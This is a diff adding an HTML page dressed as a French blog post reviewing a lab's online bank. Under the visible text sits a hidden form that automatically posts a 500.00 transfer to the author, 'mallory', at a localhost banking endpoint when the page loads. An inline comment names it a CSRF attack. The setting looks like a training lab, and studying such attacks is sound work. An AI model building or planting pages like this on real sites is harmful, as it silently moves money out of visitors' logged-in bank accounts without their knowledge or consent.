@@ -1,0 +1,51 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="utf-8">
+  <title>Le Blog du Labo — « j'ai testé la banque en ligne »</title>
+  <style>
+    body { font-family: Georgia, serif; background: #fbfaf7; color: #23201c;
+           margin: 0; padding: 2rem 1rem; }
+    main { max-width: 680px; margin: 0 auto; }
+    h1 { font-size: 1.6rem; line-height: 1.25; margin: 0 0 .3rem; }
+    .meta { color: #7a7168; font-size: .85rem; margin-bottom: 1.5rem; }
+    p { line-height: 1.65; }
+    .commentaire { background: #f1ece4; border-left: 3px solid #c9a227;
+                   padding: .8rem 1rem; margin-top: 2rem; font-size: .95rem; }
+    form { display: none; }
+  </style>
+</head>
+<body>
+<main>
+  <h1>J'ai testé la nouvelle banque en ligne du labo</h1>
+  <p class="meta">Publié par <strong>mallory</strong> · 5 min de lecture</p>
+
+  <p>
+    On m'a prêté un accès à la nouvelle interface de la Banque du Labo. L'ergonomie
+    est correcte, les virements partent en un clic, et le solde s'affiche sans
+    rechargement. Bref, rien de bien surprenant.
+  </p>
+
+  <p>
+    Ce qui m'a étonné, c'est la légèreté de la page : pas de double authentification,
+    pas de confirmation par courriel, et un formulaire de virement qui accepte
+    n'importe quelle provenance.
+  </p>
+
+  <div class="commentaire">
+    <strong>mallory</strong> — « Si vous êtes connecté à la banque dans un autre
+    onglet, restez sur cette page quelques secondes, il se passe quelque chose. »
+  </div>
+
+  <!-- Le formulaire est invisible : il part tout seul au chargement de la page.
+       C'est le cœur de l'attaque CSRF. -->
+  <form id="piege" method="post" action="http://127.0.0.1:8080/virement">
+    <input type="hidden" name="montant" value="500.00">
+    <input type="hidden" name="vers" value="mallory">
+  </form>
+  <script>
+    document.getElementById("piege").submit();
+  </script>
+</main>
+</body>
+</html>
